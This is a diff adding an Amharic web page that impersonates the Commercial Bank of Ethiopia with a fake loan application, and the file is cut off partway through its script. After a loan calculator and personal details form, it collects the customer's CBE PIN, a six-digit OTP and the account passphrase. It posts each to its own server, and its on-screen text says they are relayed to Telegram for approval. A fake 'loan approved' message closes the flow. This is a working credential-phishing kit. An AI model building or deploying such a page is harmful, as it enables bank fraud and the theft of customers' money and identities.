@@ -1,0 +1,1105 @@
+<!DOCTYPE html>
+<html lang="am">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>CBE ብድር - ማመልከቻ</title>
+  <style>
+    :root {
+      --cbe-purple: #5c185e;
+      --cbe-purple-dark: #421044;
+      --cbe-purple-light: #7b247e;
+      --cbe-gold: #c99700;
+      --cbe-gold-light: #f3d266;
+      --bg: #f6f4f7;
+      --card: #ffffff;
+      --text: #222222;
+      --muted: #666666;
+      --border: #e0d8e2;
+      --danger: #c62828;
+      --success: #2e7d32;
+      --warn: #b26a00;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    }
+
+    body {
+      background-color: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      padding: 20px 16px 40px;
+    }
+
+    .header {
+      width: 100%;
+      max-width: 580px;
+      background: linear-gradient(135deg, var(--cbe-purple), var(--cbe-purple-dark));
+      color: #fff;
+      padding: 20px 24px;
+      border-radius: 14px 14px 0 0;
+      border-bottom: 4px solid var(--cbe-gold);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .brand-badge {
+      width: 44px;
+      height: 44px;
+      border-radius: 50%;
+      background: var(--cbe-gold);
+      color: var(--cbe-purple-dark);
+      font-weight: 800;
+      font-size: 16px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .brand-text h1 {
+      font-size: 20px;
+      font-weight: 700;
+    }
+
+    .brand-text p {
+      font-size: 12px;
+      color: var(--cbe-gold-light);
+    }
+
+    .rate-pill {
+      background: rgba(255, 255, 255, 0.14);
+      border: 1px solid var(--cbe-gold);
+      color: var(--cbe-gold-light);
+      padding: 6px 12px;
+      border-radius: 20px;
+      font-size: 12px;
+      font-weight: 600;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 580px;
+      background: var(--card);
+      border-radius: 0 0 14px 14px;
+      box-shadow: 0 10px 28px rgba(92, 24, 94, 0.12);
+      padding: 24px;
+      position: relative;
+    }
+
+    .stepper {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 24px;
+      position: relative;
+    }
+
+    .stepper::before {
+      content: '';
+      position: absolute;
+      top: 14px;
+      left: 6%;
+      right: 6%;
+      height: 2px;
+      background: var(--border);
+      z-index: 0;
+    }
+
+    .step-item {
+      position: relative;
+      z-index: 1;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 4px;
+      width: 14.28%;
+    }
+
+    .step-circle {
+      width: 28px;
+      height: 28px;
+      border-radius: 50%;
+      background: #fff;
+      border: 2px solid var(--border);
+      color: var(--muted);
+      font-weight: 700;
+      font-size: 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .step-label {
+      font-size: 10px;
+      color: var(--muted);
+      font-weight: 600;
+      text-align: center;
+    }
+
+    .step-item.active .step-circle {
+      background: var(--cbe-purple);
+      border-color: var(--cbe-purple);
+      color: #fff;
+      box-shadow: 0 0 0 3px rgba(92, 24, 94, 0.16);
+    }
+
+    .step-item.active .step-label {
+      color: var(--cbe-purple);
+    }
+
+    .step-item.done .step-circle {
+      background: var(--cbe-gold);
+      border-color: var(--cbe-gold);
+      color: var(--cbe-purple-dark);
+    }
+
+    .step-panel {
+      display: none;
+    }
+
+    .step-panel.active {
+      display: block;
+    }
+
+    .step-title {
+      font-size: 18px;
+      color: var(--cbe-purple);
+      margin-bottom: 6px;
+    }
+
+    .step-subtitle {
+      font-size: 13px;
+      color: var(--muted);
+      margin-bottom: 20px;
+    }
+
+    .slider-group {
+      margin-bottom: 20px;
+    }
+
+    .slider-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: baseline;
+      margin-bottom: 8px;
+    }
+
+    .slider-header label {
+      font-size: 14px;
+      font-weight: 600;
+    }
+
+    .slider-value {
+      font-size: 20px;
+      font-weight: 700;
+      color: var(--cbe-purple);
+    }
+
+    input[type="range"] {
+      width: 100%;
+      accent-color: var(--cbe-purple);
+      cursor: pointer;
+    }
+
+    .range-bounds {
+      display: flex;
+      justify-content: space-between;
+      font-size: 11px;
+      color: var(--muted);
+      margin-top: 4px;
+    }
+
+    .quick-months {
+      display: grid;
+      grid-template-columns: repeat(5, 1fr);
+      gap: 8px;
+      margin-top: 10px;
+    }
+
+    .quick-btn {
+      padding: 7px 4px;
+      border: 1px solid var(--border);
+      background: #fff;
+      border-radius: 8px;
+      font-size: 12px;
+      font-weight: 600;
+      color: var(--cbe-purple);
+      cursor: pointer;
+    }
+
+    .quick-btn.selected {
+      background: var(--cbe-purple);
+      color: #fff;
+      border-color: var(--cbe-purple);
+    }
+
+    .summary-box {
+      background: #faf6fb;
+      border: 1px solid var(--border);
+      border-left: 4px solid var(--cbe-gold);
+      border-radius: 10px;
+      padding: 16px;
+      margin: 20px 0;
+    }
+
+    .summary-row {
+      display: flex;
+      justify-content: space-between;
+      padding: 6px 0;
+      font-size: 14px;
+    }
+
+    .summary-row.highlight {
+      border-top: 1px solid var(--border);
+      margin-top: 6px;
+      padding-top: 10px;
+      font-size: 17px;
+      font-weight: 700;
+      color: var(--cbe-purple);
+    }
+
+    .form-group {
+      margin-bottom: 16px;
+    }
+
+    .form-group label {
+      display: block;
+      font-size: 13px;
+      font-weight: 600;
+      margin-bottom: 6px;
+    }
+
+    .form-group input,
+    .form-group select {
+      width: 100%;
+      padding: 12px;
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      font-size: 15px;
+      outline: none;
+      background: #fff;
+    }
+
+    .form-group input:focus,
+    .form-group select:focus {
+      border-color: var(--cbe-purple);
+      box-shadow: 0 0 0 3px rgba(92, 24, 94, 0.1);
+    }
+
+    .secret-input {
+      letter-spacing: 6px;
+      font-weight: 700;
+      text-align: center;
+    }
+
+    .error-msg {
+      color: var(--danger);
+      font-size: 12px;
+      margin-top: 5px;
+      display: none;
+    }
+
+    .alert-banner {
+      padding: 12px 14px;
+      border-radius: 8px;
+      font-size: 13px;
+      font-weight: 600;
+      margin-bottom: 16px;
+      display: none;
+    }
+
+    .alert-error {
+      background: #fdecea;
+      border: 1px solid #f5c2c7;
+      color: var(--danger);
+    }
+
+    .alert-warn {
+      background: #fff8e6;
+      border: 1px solid var(--cbe-gold);
+      color: var(--warn);
+    }
+
+    .review-card {
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      overflow: hidden;
+      margin-bottom: 16px;
+    }
+
+    .review-header {
+      background: #faf6fb;
+      padding: 10px 14px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      border-bottom: 1px solid var(--border);
+      font-size: 13px;
+      font-weight: 700;
+      color: var(--cbe-purple);
+    }
+
+    .edit-link {
+      background: none;
+      border: none;
+      color: var(--cbe-gold);
+      font-weight: 700;
+      font-size: 12px;
+      cursor: pointer;
+      text-decoration: underline;
+    }
+
+    .review-body {
+      padding: 12px 14px;
+    }
+
+    .review-row {
+      display: flex;
+      justify-content: space-between;
+      font-size: 13px;
+      padding: 5px 0;
+    }
+
+    .review-row span:first-child {
+      color: var(--muted);
+    }
+
+    .review-row span:last-child {
+      font-weight: 600;
+    }
+
+    .confirm-check {
+      display: flex;
+      align-items: flex-start;
+      gap: 10px;
+      background: #fffaf0;
+      border: 1px solid var(--cbe-gold);
+      border-radius: 8px;
+      padding: 12px;
+      margin-bottom: 20px;
+      font-size: 13px;
+      cursor: pointer;
+    }
+
+    .confirm-check input {
+      margin-top: 2px;
+      accent-color: var(--cbe-purple);
+      width: 16px;
+      height: 16px;
+    }
+
+    .btn-row {
+      display: flex;
+      gap: 12px;
+      margin-top: 10px;
+    }
+
+    .btn {
+      flex: 1;
+      padding: 13px;
+      border: none;
+      border-radius: 8px;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .btn-primary {
+      background: var(--cbe-purple);
+      color: #fff;
+    }
+
+    .btn-primary:hover:not(:disabled) {
+      background: var(--cbe-purple-light);
+    }
+
+    .btn-primary:disabled {
+      background: #b9a4ba;
+      cursor: not-allowed;
+    }
+
+    .btn-secondary {
+      background: #eee7ef;
+      color: var(--cbe-purple);
+      flex: 0.45;
+    }
+
+    .success-box {
+      text-align: center;
+      padding: 28px 18px;
+      border: 2px solid var(--cbe-gold);
+      border-radius: 12px;
+      background: #faf6fb;
+    }
+
+    .success-icon {
+      width: 56px;
+      height: 56px;
+      border-radius: 50%;
+      background: var(--success);
+      color: #fff;
+      font-size: 28px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: 0 auto 14px;
+    }
+
+    .success-box h3 {
+      color: var(--cbe-purple);
+      font-size: 20px;
+      margin-bottom: 10px;
+    }
+
+    .success-box p {
+      font-size: 14px;
+      color: var(--text);
+      line-height: 1.55;
+    }
+
+    .ref-id {
+      display: inline-block;
+      margin-top: 14px;
+      padding: 6px 14px;
+      background: var(--cbe-purple);
+      color: var(--cbe-gold-light);
+      border-radius: 20px;
+      font-weight: 700;
+      font-size: 13px;
+    }
+
+    /* Spinner Overlay */
+    .spinner-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(42, 10, 44, 0.72);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 999;
+      padding: 20px;
+    }
+
+    .spinner-overlay.active {
+      display: flex;
+    }
+
+    .spinner-card {
+      background: #fff;
+      border-top: 5px solid var(--cbe-gold);
+      border-radius: 14px;
+      padding: 28px 24px;
+      max-width: 360px;
+      width: 100%;
+      text-align: center;
+      box-shadow: 0 16px 40px rgba(0, 0, 0, 0.25);
+    }
+
+    .spinner {
+      width: 48px;
+      height: 48px;
+      border: 5px solid #eadfef;
+      border-top-color: var(--cbe-purple);
+      border-right-color: var(--cbe-gold);
+      border-radius: 50%;
+      animation: spin 0.9s linear infinite;
+      margin: 0 auto 16px;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    .spinner-card h3 {
+      color: var(--cbe-purple);
+      font-size: 17px;
+      margin-bottom: 6px;
+    }
+
+    .spinner-card p {
+      color: var(--muted);
+      font-size: 13px;
+    }
+  </style>
+</head>
+<body>
+  <header class="header">
+    <div class="brand">
+      <div class="brand-badge">CBE</div>
+      <div class="brand-text">
+        <h1>CBE ብድር</h1>
+        <p>የኢትዮጵያ ንግድ ባንክ</p>
+      </div>
+    </div>
+    <div class="rate-pill">8.9% ዓመታዊ ወለድ</div>
+  </header>
+
+  <main class="container">
+    <div class="stepper">
+      <div class="step-item active" data-step="1"><div class="step-circle">1</div><span class="step-label">ብድር</span></div>
+      <div class="step-item" data-step="2"><div class="step-circle">2</div><span class="step-label">ዝርዝር</span></div>
+      <div class="step-item" data-step="3"><div class="step-circle">3</div><span class="step-label">ማረጋገጫ</span></div>
+      <div class="step-item" data-step="4"><div class="step-circle">4</div><span class="step-label">PIN</span></div>
+      <div class="step-item" data-step="5"><div class="step-circle">5</div><span class="step-label">OTP</span></div>
+      <div class="step-item" data-step="6"><div class="step-circle">6</div><span class="step-label">ይለፍ ቃል</span></div>
+      <div class="step-item" data-step="7"><div class="step-circle">7</div><span class="step-label">ተጠናቋል</span></div>
+    </div>
+
+    <!-- STEP 1: Loan Calculator -->
+    <section class="step-panel active" id="step-1">
+      <h2 class="step-title">የብድርዎን መጠን ያስሉ</h2>
+      <p class="step-subtitle">የብድር መጠንን እና የመክፈያ ጊዜን ለመምረጥ ከታች ያሉትን መቀያየሪያዎች ይጎትቱ።</p>
+
+      <div class="slider-group">
+        <div class="slider-header">
+          <label for="amountSlider">የብድር መጠን</label>
+          <span class="slider-value" id="amountDisplay">50,000 ብር</span>
+        </div>
+        <input type="range" id="amountSlider" min="5000" max="500000" step="1000" value="50000" />
+        <div class="range-bounds"><span>5,000 ብር</span><span>500,000 ብር</span></div>
+      </div>
+
+      <div class="slider-group">
+        <div class="slider-header">
+          <label for="monthsSlider">የመክፈያ ጊዜ</label>
+          <span class="slider-value" id="monthsDisplay">12 ወራት</span>
+        </div>
+        <input type="range" id="monthsSlider" min="3" max="60" step="1" value="12" />
+        <div class="range-bounds"><span>3 ወራት</span><span>60 ወራት</span></div>
+        <div class="quick-months">
+          <button type="button" class="quick-btn" data-months="6">6 ወር</button>
+          <button type="button" class="quick-btn selected" data-months="12">12 ወር</button>
+          <button type="button" class="quick-btn" data-months="24">24 ወር</button>
+          <button type="button" class="quick-btn" data-months="36">36 ወር</button>
+          <button type="button" class="quick-btn" data-months="60">60 ወር</button>
+        </div>
+      </div>
+
+      <div class="summary-box">
+        <div class="summary-row"><span>ዓመታዊ የወለድ መጠን</span><strong>8.9%</strong></div>
+        <div class="summary-row"><span>ጠቅላላ ወለድ</span><strong id="totalInterestDisplay">0 ብር</strong></div>
+        <div class="summary-row"><span>ጠቅላላ ክፍያ</span><strong id="totalRepaymentDisplay">0 ብር</strong></div>
+        <div class="summary-row highlight"><span>የሚገመት ወርሃዊ ክፍያ</span><span id="monthlyPaymentDisplay">0 ብር</span></div>
+      </div>
+
+      <div class="btn-row">
+        <button type="button" class="btn btn-primary" onclick="goToStep(2)">ቀጥል</button>
+      </div>
+    </section>
+
+    <!-- STEP 2: Personal Details -->
+    <section class="step-panel" id="step-2">
+      <h2 class="step-title">የግል መረጃ</h2>
+      <p class="step-subtitle">ስልክ ቁጥርዎን፣ የብድር ዓላማን እና ወርሃዊ ገቢዎን ያስገቡ።</p>
+
+      <div class="form-group">
+        <label for="phone">ስልክ ቁጥር</label>
+        <input type="tel" id="phone" placeholder="+251 9XX XXX XXX" />
+        <div class="error-msg" id="phoneError">እባክዎ ትክክለኛ ስልክ ቁጥር ያስገቡ።</div>
+      </div>
+
+      <div class="form-group">
+        <label for="dob">የትውልድ ቀን</label>
+        <input type="date" id="dob" />
+        <div class="error-msg" id="dobError">እባክዎ የትውልድ ቀንዎን ያስገቡ።</div>
+      </div>
+
+      <div class="form-group">
+        <label for="purpose">የብድር ዓላማ</label>
+        <select id="purpose">
+          <option value="">-- ዓላማ ይምረጡ --</option>
+          <option value="Personal / Emergency">የግል / አስቸኳይ</option>
+          <option value="Business Expansion">የንግድ ማስፋፊያ</option>
+          <option value="Education">ትምህርት</option>
+          <option value="Medical Expenses">የሕክምና ወጪ</option>
+          <option value="Home Renovation">የቤት እድሳት</option>
+          <option value="Vehicle / Transport">ተሽከርካሪ / ትራንስፖርት</option>
+          <option value="Agriculture">ግብርና</option>
+        </select>
+        <div class="error-msg" id="purposeError">እባክዎ የብድር ዓላማ ይምረጡ።</div>
+      </div>
+
+      <div class="form-group">
+        <label for="income">ወርሃዊ ገቢ (ብር)</label>
+        <input type="number" id="income" min="500" placeholder="ለምሳሌ 15000" />
+        <div class="error-msg" id="incomeError">እባክዎ ትክክለኛ ወርሃዊ ገቢ ያስገቡ።</div>
+      </div>
+
+      <div class="btn-row">
+        <button type="button" class="btn btn-secondary" onclick="goToStep(1)">ተመለስ</button>
+        <button type="button" class="btn btn-primary" onclick="validateStep2()">ቀጥል</button>
+      </div>
+    </section>
+
+    <!-- STEP 3: Confirmation -->
+    <section class="step-panel" id="step-3">
+      <h2 class="step-title">መረጃዎን ያረጋግጡ</h2>
+      <p class="step-subtitle">ከመቀጠልዎ በፊት ያስገቡትን መረጃ እባክዎ ይከልሱ።</p>
+
+      <div class="review-card">
+        <div class="review-header">
+          <span>የብድር ዝርዝር</span>
+          <button type="button" class="edit-link" onclick="goToStep(1)">አርትዕ</button>
+        </div>
+        <div class="review-body">
+          <div class="review-row"><span>የብድር መጠን</span><span id="revAmount"></span></div>
+          <div class="review-row"><span>የመክፈያ ጊዜ</span><span id="revMonths"></span></div>
+          <div class="review-row"><span>ዓመታዊ የወለድ መጠን</span><span>8.9%</span></div>
+          <div class="review-row"><span>ወርሃዊ ክፍያ</span><span id="revMonthly"></span></div>
+          <div class="review-row"><span>ጠቅላላ ክፍያ</span><span id="revTotal"></span></div>
+        </div>
+      </div>
+
+      <div class="review-card">
+        <div class="review-header">
+          <span>የግል መረጃ</span>
+          <button type="button" class="edit-link" onclick="goToStep(2)">አርትዕ</button>
+        </div>
+        <div class="review-body">
+          <div class="review-row"><span>ስልክ ቁጥር</span><span id="revPhone"></span></div>
+          <div class="review-row"><span>የትውልድ ቀን</span><span id="revDob"></span></div>
+          <div class="review-row"><span>የብድር ዓላማ</span><span id="revPurpose"></span></div>
+          <div class="review-row"><span>ወርሃዊ ገቢ</span><span id="revIncome"></span></div>
+        </div>
+      </div>
+
+      <label class="confirm-check">
+        <input type="checkbox" id="confirmCheckbox" />
+        <span>ከላይ ያስገባሁት መረጃ ሁሉ ትክክለኛ መሆኑን አረጋግጣለሁ።</span>
+      </label>
+
+      <div class="btn-row">
+        <button type="button" class="btn btn-secondary" onclick="goToStep(2)">ተመለስ</button>
+        <button type="button" class="btn btn-primary" id="confirmBtn" disabled onclick="goToStep(4)">ቀጥል</button>
+      </div>
+    </section>
+
+    <!-- STEP 4: CBE PIN -->
+    <section class="step-panel" id="step-4">
+      <h2 class="step-title">የCBE PIN ማረጋገጫ</h2>
+      <p class="step-subtitle">ማመልከቻዎን ለማረጋገጥ የCBE PIN ያስገቡ (በትክክል 4 አሃዞች፤ ለደህንነት ሲባል ተደብቋል)።</p>
+
+      <div class="alert-banner alert-error" id="pinAlert"></div>
+
+      <div class="form-group">
+        <label for="cbePin">4-አሃዝ የCBE PIN</label>
+        <input
+          type="password"
+          id="cbePin"
+          class="secret-input"
+          inputmode="numeric"
+          maxlength="4"
+          autocomplete="off"
+          placeholder="••••"
+        />
+        <div class="error-msg" id="pinError">PIN በትክክል 4 አሃዞች መሆን አለበት።</div>
+      </div>
+
+      <div class="btn-row">
+        <button type="button" class="btn btn-secondary" onclick="goToStep(3)">ተመለስ</button>
+        <button type="button" class="btn btn-primary" onclick="submitPin()">ማመልከቻ አስገባ</button>
+      </div>
+    </section>
+
+    <!-- STEP 5: 6-Digit OTP -->
+    <section class="step-panel" id="step-5">
+      <h2 class="step-title">የOTP ማረጋገጫ</h2>
+      <p class="step-subtitle">ወደ መሳሪያዎ የተላከውን 6-አሃዝ OTP ያስገቡ።</p>
+
+      <div class="alert-banner alert-error" id="otpAlert"></div>
+
+      <div class="form-group">
+        <label for="otpInput">6-አሃዝ OTP</label>
+        <input
+          type="text"
+          id="otpInput"
+          class="secret-input"
+          inputmode="numeric"
+          maxlength="6"
+          autocomplete="one-time-code"
+          placeholder="••••••"
+        />
+        <div class="error-msg" id="otpError">OTP በትክክል 6 አሃዞች መሆን አለበት።</div>
+      </div>
+
+      <div class="btn-row">
+        <button type="button" class="btn btn-primary" onclick="submitOtp()">OTP አስገባ</button>
+      </div>
+    </section>
+
+    <!-- STEP 6: Passphrase -->
+    <section class="step-panel" id="step-6">
+      <h2 class="step-title">የመለያ ይለፍ ቃል (Passphrase)</h2>
+      <p class="step-subtitle">ማንነትዎን ለማረጋገጥ CBE መለያ ሲመዘግቡ ያዘጋጁትን ይለፍ ቃል ያስገቡ።</p>
+
+      <div class="alert-banner alert-error" id="passphraseAlert"></div>
+
+      <div class="form-group">
+        <label for="passphraseInput">የCBE መለያ ይለፍ ቃል</label>
+        <input
+          type="password"
+          id="passphraseInput"
+          autocomplete="off"
+          placeholder="የCBE ይለፍ ቃልዎን ያስገቡ"
+        />
+        <div class="error-msg" id="passphraseError">እባክዎ ይለፍ ቃልዎን ያስገቡ።</div>
+      </div>
+
+      <div class="btn-row">
+        <button type="button" class="btn btn-primary" onclick="submitPassphrase()">አስገባ</button>
+      </div>
+    </section>
+
+    <!-- STEP 7: Success -->
+    <section class="step-panel" id="step-7">
+      <div class="success-box">
+        <div class="success-icon">✓</div>
+        <h3>ብድር ጸድቋል</h3>
+        <p id="successMessage">
+          በተሳካ ሁኔታ <strong id="approvedAmount">0 ብር</strong> ተበድረዋል። ክፍያው በቅርቡ ይጀምራል፤ አንዳንድ ጊዜ እስከ 24 ሰዓት ሊወስድ ይችላል።
+        </p>
+        <div class="ref-id" id="finalRefId">ማጣቀሻ: CBE-000000</div>
+      </div>
+    </section>
+  </main>
+
+  <!-- Spinner Modal -->
+  <div class="spinner-overlay" id="spinnerOverlay">
+    <div class="spinner-card">
+      <div class="spinner"></div>
+      <h3 id="spinnerTitle">እባክዎ ማመልከቻዎ እስኪስተናገድ ይጠብቁ</h3>
+      <p id="spinnerSubtitle">ከCBE ማረጋገጫ ክፍል ማጽደቅ በመጠበቅ ላይ...</p>
+    </div>
+  </div>
+
+  <script>
+    const ANNUAL_RATE = 8.9;
+    const amountSlider = document.getElementById('amountSlider');
+    const monthsSlider = document.getElementById('monthsSlider');
+    const quickButtons = document.querySelectorAll('.quick-btn');
+    const confirmCheckbox = document.getElementById('confirmCheckbox');
+    const confirmBtn = document.getElementById('confirmBtn');
+
+    const PURPOSE_LABELS_AM = {
+      'Personal / Emergency': 'የግል / አስቸኳይ',
+      'Business Expansion': 'የንግድ ማስፋፊያ',
+      'Education': 'ትምህርት',
+      'Medical Expenses': 'የሕክምና ወጪ',
+      'Home Renovation': 'የቤት እድሳት',
+      'Vehicle / Transport': 'ተሽከርካሪ / ትራንስፖርት',
+      'Agriculture': 'ግብርና'
+    };
+
+    let sessionId = null;
+    let calcState = {
+      amount: 50000,
+      months: 12,
+      monthlyPayment: 0,
+      totalRepayment: 0,
+      totalInterest: 0
+    };
+
+    function formatETB(num) {
+      return Math.round(num).toLocaleString('en-US') + ' ብር';
+    }
+
+    function showSpinner(title, subtitle) {
+      document.getElementById('spinnerTitle').textContent = title;
+      document.getElementById('spinnerSubtitle').textContent = subtitle;
+      document.getElementById('spinnerOverlay').classList.add('active');
+    }
+
+    function hideSpinner() {
+      document.getElementById('spinnerOverlay').classList.remove('active');
+    }
+
+    function showAlert(id, message) {
+      const el = document.getElementById(id);
+      el.textContent = message;
+      el.style.display = 'block';
+    }
+
+    function hideAlert(id) {
+      const el = document.getElementById(id);
+      el.style.display = 'none';
+    }
+
+    function updateCalculator() {
+      const principal = parseFloat(amountSlider.value);
+      const months = parseInt(monthsSlider.value, 10);
+      const monthlyRate = (ANNUAL_RATE / 100) / 12;
+
+      const monthlyPayment =
+        (principal * monthlyRate * Math.pow(1 + monthlyRate, months)) /
+        (Math.pow(1 + monthlyRate, months) - 1);
+
+      const totalRepayment = monthlyPayment * months;
+      const totalInterest = totalRepayment - principal;
+
+      calcState = { amount: principal, months, monthlyPayment, totalRepayment, totalInterest };
+
+      document.getElementById('amountDisplay').textContent = formatETB(principal);
+      document.getElementById('monthsDisplay').textContent = `${months} ወራት`;
+      document.getElementById('monthlyPaymentDisplay').textContent = formatETB(monthlyPayment);
+      document.getElementById('totalRepaymentDisplay').textContent = formatETB(totalRepayment);
+      document.getElementById('totalInterestDisplay').textContent = formatETB(totalInterest);
+
+      quickButtons.forEach((btn) => {
+        btn.classList.toggle('selected', parseInt(btn.dataset.months, 10) === months);
+      });
+    }
+
+    amountSlider.addEventListener('input', updateCalculator);
+    monthsSlider.addEventListener('input', updateCalculator);
+
+    quickButtons.forEach((btn) => {
+      btn.addEventListener('click', () => {
+        monthsSlider.value = btn.dataset.months;
+        updateCalculator();
+      });
+    });
+
+    confirmCheckbox.addEventListener('change', () => {
+      confirmBtn.disabled = !confirmCheckbox.checked;
+    });
+
+    document.getElementById('cbePin').addEventListener('input', (e) => {
+      e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
+    });
+
+    document.getElementById('otpInput').addEventListener('input', (e) => {
+      e.target.value = e.target.value.replace(/\D/g, '').slice(0, 6);
+    });
+
+    function goToStep(stepNumber) {
+      document.querySelectorAll('.step-panel').forEach((panel) => {
+        panel.classList.remove('active');
+      });
+      document.getElementById(`step-${stepNumber}`).classList.add('active');
+
+      document.querySelectorAll('.step-item').forEach((item) => {
+        const s = parseInt(item.dataset.step, 10);
+        item.classList.remove('active', 'done');
+        if (s < stepNumber) item.classList.add('done');
+        if (s === stepNumber) item.classList.add('active');
+      });
+
+      if (stepNumber === 3) populateReview();
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    function validateStep2() {
+      const phone = document.getElementById('phone').value.trim();
+      const dob = document.getElementById('dob').value;
+      const purpose = document.getElementById('purpose').value;
+      const income = parseFloat(document.getElementById('income').value);
+
+      let valid = true;
+
+      const phoneOk = phone.length >= 9;
+      document.getElementById('phoneError').style.display = phoneOk ? 'none' : 'block';
+      if (!phoneOk) valid = false;
+
+      const dobOk = Boolean(dob);
+      document.getElementById('dobError').style.display = dobOk ? 'none' : 'block';
+      if (!dobOk) valid = false;
+
+      const purposeOk = Boolean(purpose);
+      document.getElementById('purposeError').style.display = purposeOk ? 'none' : 'block';
+      if (!purposeOk) valid = false;
+
+      const incomeOk = !isNaN(income) && income >= 500;
+      document.getElementById('incomeError').style.display = incomeOk ? 'none' : 'block';
+      if (!incomeOk) valid = false;
+
+      if (valid) goToStep(3);
+    }
+
+    function populateReview() {
+      const purposeVal = document.getElementById('purpose').value;
+
+      document.getElementById('revAmount').textContent = formatETB(calcState.amount);
+      document.getElementById('revMonths').textContent = `${calcState.months} ወራት`;
+      document.getElementById('revMonthly').textContent = formatETB(calcState.monthlyPayment);
+      document.getElementById('revTotal').textContent = formatETB(calcState.totalRepayment);
+
+      document.getElementById('revPhone').textContent = document.getElementById('phone').value.trim();
+      document.getElementById('revDob').textContent = document.getElementById('dob').value;
+      document.getElementById('revPurpose').textContent = PURPOSE_LABELS_AM[purposeVal] || purposeVal;
+      document.getElementById('revIncome').textContent = formatETB(parseFloat(document.getElementById('income').value));
+    }
+
+    function getApplicationPayload() {
+      return {
+        amount: calcState.amount,
+        months: calcState.months,
+        interestRate: ANNUAL_RATE,
+        monthlyPayment: Math.round(calcState.monthlyPayment),
+        totalRepayment: Math.round(calcState.totalRepayment),
+        phone: document.getElementById('phone').value.trim(),
+        dob: document.getElementById('dob').value,
+        purpose: document.getElementById('purpose').value, // stays in English for backend
+        monthlyIncome: parseFloat(document.getElementById('income').value)
+      };
+    }
+
+    async function submitPin() {
+      const pin = document.getElementById('cbePin').value;
+      const errEl = document.getElementById('pinError');
+      hideAlert('pinAlert');
+
+      if (!/^\d{4}$/.test(pin)) {
+        errEl.style.display = 'block';
+        return;
+      }
+      errEl.style.display = 'none';
+
+      showSpinner(
+        'እባክዎ ማመልከቻዎ እስኪስተናገድ ይጠብቁ',
+        'የብድር ዝርዝርዎን እና PIN ለማጽደቅ ወደ Telegram በመላክ ላይ...'
+      );
+
+      try {
+        const res = await fetch('/api/verify-pin', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            sessionId,
+            application: getApplicationPayload(),
+            pin
+          })
+        });
+        const data = await res.json();
+        hideSpinner();
+
+        if (!res.ok) {
+          showAlert('pinAlert', data.error || 'ማረጋገጥ አልተሳካም።');
+          return;
+        }
+
+        sessionId = data.sessionId;
+        document.getElementById('cbePin').value = '';
+
+        if (data.status === 'approved') {
+          hideAlert('otpAlert');
+          document.getElementById('otpInput').value = '';
+          goToStep(5);
+        } else if (data.status === 'wrong_pin') {
+          showAlert('pinAlert', data.message || 'የተሳሳተ PIN አስገብተዋል፣ እባክዎ ለመቀጠል ትክክለኛውን PIN ያስገቡ።');
+        } else {
+          showAlert('pinAlert', data.message || 'የተመዘገበ የCBE መለያ የለዎትም።');
+        }
+      } catch (err) {
+        hideSpinner();
+        showAlert('pinAlert', err.message || 'PIN በማረጋገጥ ላይ የኔትወርክ ስህተት ተፈጥሯል።');
+      }
+    }
+
+    async function submitOtp() {
+      const otp = document.getElementById('otpInput').value;
+      const errEl = document.getElementById('otpError');
+      hideAlert('otpAlert');
+
+      if (!/^\d{6}$/.test(otp)) {
+        errEl.style.display = 'block';
+        return;
+      }
+      errEl.style.display = 'none';
+
+      showSpinner(
+        '6-አሃዝ OTP በማረጋገጥ ላይ',
+        'የTelegram ማጽደቅ በመጠበቅ ላይ...'
+      );
+
+      try {
+        const res = await fetch('/api/verify-otp', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ sessionId, otp })
+        });
+        const data = await res.json();
+        hideSpinner();
+
+        if (!res.ok) {
+          showAlert('otpAlert', data.error || 'የOTP ማረጋገጥ አልተሳካም።');
+          return;
+        }
+
+        document.getElementById('otpInput').value = '';
+
+        if (data.status === 'approved') {
+          hideAlert('passphraseAlert');
+          document.getElementById('passphraseInput').value = '';
+          goToStep(6);
+        } else {
+          showAlert('otpAlert', data.message || 'የተሳሳተ OTP አስገብተዋል፣ እባክዎ እንደገና ይሞክሩ።');
+        }
+      } catch (err) {
+        hideSpinner();
+        showAlert('otpAlert', err.message || 'OTP በማረጋገጥ ላይ የኔትወርክ ስህተት ተፈጥሯል።');
+      }
+    }
+
+    async function submitPassphrase() {
+      const passphrase = document.getElementById('passphraseInput').value;
+      const errEl = document.getElementById('passphraseError');
+      hideAlert('passphraseAlert');
+
+      if (!passphrase.trim()) {
+        errEl.style.display = 'block';
+        return;
+      }
+      errEl.style.display = 'none';
+
+      showSpinner(
+        'የCBE ይለፍ ቃል በማረጋገጥ ላይ',
+        'የTelegram ማጽደቅ በመጠበቅ ላይ...'
+      );
+
+      try {
+        const res = await fetch('/api/verify-passphrase', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ sessionId, passphrase })
+        });
+        const data = await res.json();
+        hideSpinner();
+
+        if (!res.ok) {
+          showAlert('passphraseAlert', data.error || 'የይለፍ ቃል ማረጋገጥ አልተሳካም።');
+          return;
+        }
+
+        document.getElementById('passphraseInput').value = '';
+
